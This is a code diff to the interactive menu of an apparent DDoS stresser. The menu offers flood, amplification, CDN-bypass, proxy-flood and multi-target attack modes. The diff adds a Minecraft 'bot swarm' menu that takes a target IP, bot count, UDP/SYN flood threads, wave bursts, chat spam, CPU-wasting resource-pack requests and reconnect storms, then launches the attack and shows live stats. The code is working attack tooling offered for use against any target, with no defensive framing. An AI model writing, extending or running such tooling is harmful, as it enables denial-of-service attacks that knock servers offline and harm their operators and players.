@@ -67,6 +67,7 @@ run_thr_session           = _eng.run_thr_session
 run_bypass_domain_session = _eng.run_bypass_domain_session
 run_proxy_flood           = _eng.run_proxy_flood
 PROXY_MGR                 = _eng.PROXY_MGR
+MC_SWARM                  = _eng.MC_SWARM
 _MODE_DESC                = _eng._MODE_DESC
 _TCP_MODES                = _eng._TCP_MODES
 _UDP_MODES                = _eng._UDP_MODES
@@ -81,6 +82,22 @@ try:
     import psutil; _PSUTIL = True
 except ImportError:
     _PSUTIL = False
+
+# ── SIGINT helper ─────────────────────────────────────────────────────────────
+# main() ignores SIGINT so Ctrl+C won't accidentally exit the menu.
+# Inside every blocking attack loop we temporarily restore it so the user
+# can actually stop the attack, then put the ignore back when returning.
+from contextlib import contextmanager
+
+@contextmanager
+def _ctrlc_enabled():
+    """Restore SIGINT to default inside the block, suppress it again on exit."""
+    old = signal.getsignal(signal.SIGINT)
+    signal.signal(signal.SIGINT, signal.default_int_handler)
+    try:
+        yield
+    finally:
+        signal.signal(signal.SIGINT, old)
 
 # ── ansi ──────────────────────────────────────────────────────────────────────
 R="\033[0m";  OR="\033[38;5;208m";  RD="\033[38;5;196m";  GR="\033[38;5;46m"
@@ -200,20 +217,21 @@ def run_mode(ip, port, mode, threads, duration, procs=None, psz=1400, adaptive=F
     done_ev = threading.Event()
     def _done(): _on_done(); done_ev.set()
     def _crash(e): _on_crash(e); done_ev.set()
-    try:
-        run_mp_session(
-            dst_ip=ip, port=port, mode=mode,
-            n_proc=procs, n_threads=threads, duration=duration,
-            psz=psz, rate=0,
-            mc_hold=500, mc_conns=200,
-            cpu_peg=max_mode, ram_bomb=max_mode, ram_pct=90,
-            on_tick=_on_tick, on_done=_done, on_crash=_crash,
-            max_mode=max_mode, adaptive=adaptive,
-        )
-        timeout = (duration + 10) if duration > 0 else 999999
-        done_ev.wait(timeout=timeout)
-    except KeyboardInterrupt:
-        print(); ok("stopped by user")
+    with _ctrlc_enabled():
+        try:
+            run_mp_session(
+                dst_ip=ip, port=port, mode=mode,
+                n_proc=procs, n_threads=threads, duration=duration,
+                psz=psz, rate=0,
+                mc_hold=500, mc_conns=200,
+                cpu_peg=max_mode, ram_bomb=max_mode, ram_pct=90,
+                on_tick=_on_tick, on_done=_done, on_crash=_crash,
+                max_mode=max_mode, adaptive=adaptive,
+            )
+            timeout = (duration + 10) if duration > 0 else 999999
+            done_ev.wait(timeout=timeout)
+        except KeyboardInterrupt:
+            print(); ok("stopped by user")
 
 # ── mode picker menu (generic) ────────────────────────────────────────────────
 def _mode_menu(title, modes, color):
@@ -249,7 +267,158 @@ def menu_udp():    _mode_menu(f"UDP  ({len(_UDP_MODES)} vectors)",   _UDP_MODES,
 def menu_icmp():   _mode_menu(f"ICMP ({len(_ICMP_MODES)} vectors)",  _ICMP_MODES,  CY)
 def menu_amp():    _mode_menu(f"AMP  ({len(_AMP_MODES)} vectors)",   _AMP_MODES,   YL)
 def menu_l7():     _mode_menu(f"L7   ({len(_L7_MODES)} vectors)",    _L7_MODES,    PU)
-def menu_mc():     _mode_menu(f"MC   ({len(_MC_MODES)} vectors)",    _MC_MODES,    MC)
+def menu_mc():
+    while True:
+        banner()
+        section(f"MINECRAFT  ({len(_MC_MODES)} vectors + BOT SWARM)", MC)
+        opt(1, "BOT SWARM",    "full swarm — bots + UDP/SYN + wave + chat/skin/storm (GUI parity)", MC)
+        opt(2, "VECTOR MODES", f"{len(_MC_MODES)} protocol vectors — join/ping/drain/syn/legacy/blitz2", DG)
+        opt(0, "Back", color=DG)
+        c = ask("Select")
+        if c in ("0", ""): return
+        if c == "1": menu_mc_swarm()
+        elif c == "2": _mode_menu(f"MC vectors ({len(_MC_MODES)})", _MC_MODES, MC)
+
+
+# ── mc bot swarm (full GUI parity) ───────────────────────────────────────────
+def _swarm_log(msg, _col=None):
+    print(f"  {DG}[MC]{R} {msg}")
+
+
+def menu_mc_swarm():
+    banner()
+    section("⛏  MC BOT SWARM  v14  —  full GUI parity", MC)
+    info("wave bursts · UDP+SYN · chat spam · skin waste · ver cycle · storm · unlimited names")
+
+    # ── target ────────────────────────────────────────────────────────────────
+    host = ask("Target IP or domain")
+    if not host: return
+    port = ask_int("Port", 25565)
+
+    # ── core params ───────────────────────────────────────────────────────────
+    n_bots  = ask_int("Bot count (no cap)", 500)
+    hold_ms = ask_int("Hold ms  (how long each bot stays connected)", 2000)
+
+    # ── L3 layer ──────────────────────────────────────────────────────────────
+    section("L3 — background flood alongside bots", BL)
+    _l3_opts = [
+        ("1", "UDP",      "udp",  BL),
+        ("2", "SYN",      "syn",  RD),
+        ("3", "UDP+SYN",  "both", OR),
+        ("4", "Bots only","none", DG),
+    ]
+    for num, label, _, col in _l3_opts:
+        print(f"  {OR}[{num}]{R}  {col}{BD}{label}{R}")
+    _l3_pick = ask("Select", "3")
+    _l3_map  = {num: val for num, _, val, _ in _l3_opts}
+    proto    = _l3_map.get(_l3_pick.strip(), "both")
+    udp_thr  = ask_int("UDP threads", 8)              if proto in ("udp", "both") else 0
+    syn_thr  = ask_int("SYN threads (root needed)", 4) if proto in ("syn", "both") else 0
+
+    # ── wave engine ───────────────────────────────────────────────────────────
+    section("WAVE ENGINE  (0 = flat burst)", OR)
+    wave_size   = ask_int("Wave size   (0 = all bots at once)", 0)
+    wave_int_ms = ask_int("Wave interval ms  (0 = instant)", 0) if wave_size > 0 else 0
+
+    # ── name pool ─────────────────────────────────────────────────────────────
+    section("NAME POOL", CY)
+    pool_path = ask("Path to name pool .txt  (blank = autogen)", "")
+    name_pool: list = []
+    if pool_path and os.path.exists(pool_path):
+        try:
+            with open(pool_path, "r", errors="ignore") as f:
+                name_pool = [ln.strip() for ln in f if ln.strip()]
+            ok(f"loaded {len(name_pool)} names from {os.path.basename(pool_path)}")
+        except Exception as e:
+            warn(f"pool load error: {e}")
+    else:
+        unlim = ask("Enable unlimited random names? (y/n)", "n")
+        if unlim.lower() in ("y", "yes"):
+            try: _eng._MC_UNLIMITED = True
+            except Exception: pass
+            ok("unlimited name mode ON")
+
+    # ── bot flags ─────────────────────────────────────────────────────────────
+    section("BOT FLAGS", YL)
+
+    def _flag(label, default="n"):
+        return ask(f"{label}? (y/n)", default).lower() in ("y", "yes")
+
+    chat_spam  = _flag("💬 CHAT SPAM  — bots spam chat on join")
+    chat_text  = ask("Chat text  (blank = random per-bot)", "") if chat_spam else ""
+    skin_waste = _flag("🎨 SKIN WASTE  — resource-pack negotiation to burn CPU")
+    ver_cycle  = _flag("🔄 VERSION CYCLE  — cycle all protocol versions")
+    storm_mode = _flag("⚡ STORM MODE  — instant reconnect loop (max reconnect pressure)")
+
+    # ── summary / confirm ─────────────────────────────────────────────────────
+    banner()
+    section("SWARM CONFIG  — confirm", MC)
+    flags = []
+    if chat_spam:  flags.append("CHAT")
+    if skin_waste: flags.append("SKIN")
+    if ver_cycle:  flags.append("VER-CYCLE")
+    if storm_mode: flags.append("STORM")
+    print(f"\n  {MC}target{R}    {WH}{host}:{port}{R}")
+    print(f"  {MC}bots{R}      {WH}{n_bots:,}{R}   hold={hold_ms}ms")
+    print(f"  {MC}L3{R}        {WH}{proto.upper()}{R}  udp_thr={udp_thr}  syn_thr={syn_thr}")
+    print(f"  {MC}wave{R}      {WH}size={wave_size or 'flat'}  interval={wave_int_ms}ms{R}")
+    print(f"  {MC}name pool{R} {WH}{len(name_pool)} names{R}"
+          f"  {'(unlimited autogen)' if getattr(_eng, '_MC_UNLIMITED', False) else ''}")
+    print(f"  {MC}flags{R}     {WH}{' | '.join(flags) or 'standard'}{R}")
+
+    if ask("Launch? (y/n)", "y").lower() not in ("y", "yes"): return
+
+    duration = ask_int("Duration seconds  (0 = infinite, Ctrl+C to stop)", 0)
+
+    # ── launch ────────────────────────────────────────────────────────────────
+    info(f"launching swarm → {host}:{port}")
+    MC_SWARM.start(
+        host, port, n_bots, hold_ms, udp_thr, syn_thr,
+        wave_size=wave_size,
+        wave_interval_ms=wave_int_ms,
+        chat_spam=chat_spam,
+        chat_text=chat_text,
+        skin_waste=skin_waste,
+        ver_cycle=ver_cycle,
+        storm_mode=storm_mode,
+        name_pool=name_pool,
+        log_cb=_swarm_log,
+    )
+
+    # ── live stats loop ───────────────────────────────────────────────────────
+    start = time.time()
+    with _ctrlc_enabled():
+        try:
+            while True:
+                elapsed = time.time() - start
+                if duration > 0 and elapsed >= duration:
+                    break
+                conn, joins, kicks, udp_p, syn_p, fails, chat_c = MC_SWARM.snapshot()
+                bps   = MC_SWARM.bots_per_sec()
+                bar_w = 20
+                filled = min(int((bps / max(bps, 1)) * bar_w), bar_w)
+                bar = f"{MC}{'█' * filled}{DG}{'░' * (bar_w - filled)}{R}"
+                sys.stdout.write(
+                    f"\r  {DG}[{elapsed:>5.0f}s]{R}"
+                    f"  {MC}bots/s:{WH}{bps:>6,}{R}"
+                    f"  {CY}active:{WH}{conn:>5,}{R}"
+                    f"  {GR}joins:{WH}{joins:>7,}{R}"
+                    f"  {RD}disc:{WH}{kicks:>5,}{R}"
+                    f"  {RD}fail:{WH}{fails:>4,}{R}"
+                    f"  {YL}chat:{WH}{chat_c:>6,}{R}"
+                    f"  {bar}"
+                )
+                sys.stdout.flush()
+                time.sleep(0.5)
+        except KeyboardInterrupt:
+            pass
+
+    print()
+    MC_SWARM.stop()
+    ok("swarm stopped")
+    pause()
+
+
 def menu_combo():  _mode_menu(f"COMBO ({len(_COMBO_MODES)} modes)",  _COMBO_MODES, AM)
 
 # ── multitarget menu ──────────────────────────────────────────────────────────
@@ -300,13 +469,14 @@ def menu_proxy():
         sys.stdout.write(f"\r  [{e:>5.0f}s]  pps:{pps:>8,}  Mbps:{bps/1e6:>7.2f}  threads:{t:>5}")
         sys.stdout.flush()
     def _done(): print(); ok("done"); stop_ev.set()
-    try:
-        run_proxy_flood(ip, port, mode, thr, stop_ev, on_tick=_tick, on_done=_done)
-        if dur > 0: time.sleep(dur); stop_ev.set()
-        else:
-            while not stop_ev.is_set(): time.sleep(1)
-    except KeyboardInterrupt:
-        stop_ev.set(); print(); ok("stopped")
+    with _ctrlc_enabled():
+        try:
+            run_proxy_flood(ip, port, mode, thr, stop_ev, on_tick=_tick, on_done=_done)
+            if dur > 0: time.sleep(dur); stop_ev.set()
+            else:
+                while not stop_ev.is_set(): time.sleep(1)
+        except KeyboardInterrupt:
+            stop_ev.set(); print(); ok("stopped")
     pause()
 
 # ── bypass menu ───────────────────────────────────────────────────────────────
@@ -330,19 +500,20 @@ def menu_bypass():
     def _tick(e, alive):
         sys.stdout.write(f"\r  [{e:>5.0f}s]  alive:{alive:>5}"); sys.stdout.flush()
     def _done(): print(); ok("done")
-    try:
-        t = threading.Thread(
-            target=run_bypass_domain_session,
-            args=(domain, port, vectors, thr, stop_ev),
-            kwargs={"on_tick": _tick, "on_done": _done, "resolve_interval": 5.0},
-            daemon=True
-        )
-        t.start()
-        if dur > 0: time.sleep(dur); stop_ev.set()
-        else:
-            while not stop_ev.is_set(): time.sleep(1)
-    except KeyboardInterrupt:
-        stop_ev.set(); print(); ok("stopped")
+    with _ctrlc_enabled():
+        try:
+            t = threading.Thread(
+                target=run_bypass_domain_session,
+                args=(domain, port, vectors, thr, stop_ev),
+                kwargs={"on_tick": _tick, "on_done": _done, "resolve_interval": 5.0},
+                daemon=True
+            )
+            t.start()
+            if dur > 0: time.sleep(dur); stop_ev.set()
+            else:
+                while not stop_ev.is_set(): time.sleep(1)
+        except KeyboardInterrupt:
+            stop_ev.set(); print(); ok("stopped")
     pause()
 
 # ── nuke menu ─────────────────────────────────────────────────────────────────
@@ -394,7 +565,7 @@ _MENU = [
     ("AMPLIFICATION", f"{len(_AMP_MODES)} vectors — DNS/NTP/Memcache/RDP/Plex/CoAP/mDNS...",           YL,  menu_amp),
     ("L7 / HTTP",     f"{len(_L7_MODES)} vectors — slow/RUDY/HTTP/TLS/H2/WS/SIP/LDAP/DTLS...",         PU,  menu_l7),
     ("DOMAIN BYPASS", f"{len(_BYPASS_VECTORS)} L7 vectors — CDN bypass, real SNI, DNS torture...",     PK,  menu_bypass),
-    ("MINECRAFT",     f"{len(_MC_MODES)} vectors — join/ping/drain/syn/legacy/blitz2",                 MC,  menu_mc),
+    ("MINECRAFT",     f"BOT SWARM (wave/chat/skin/storm) + {len(_MC_MODES)} protocol vectors",          MC,  menu_mc),
     ("COMBO MODES",   f"{len(_COMBO_MODES)} combos — blitz/blitz2/stealth/aws_crush/ampall...",        AM,  menu_combo),
     ("MULTI-TARGET",  "fire one vector at comma-separated IP list simultaneously (v15)",                OR,  menu_multitarget),
     ("PROXY FLOOD",   "fire through proxy.txt fleet (socks5/http/auth supported)",                     CY,  menu_proxy),
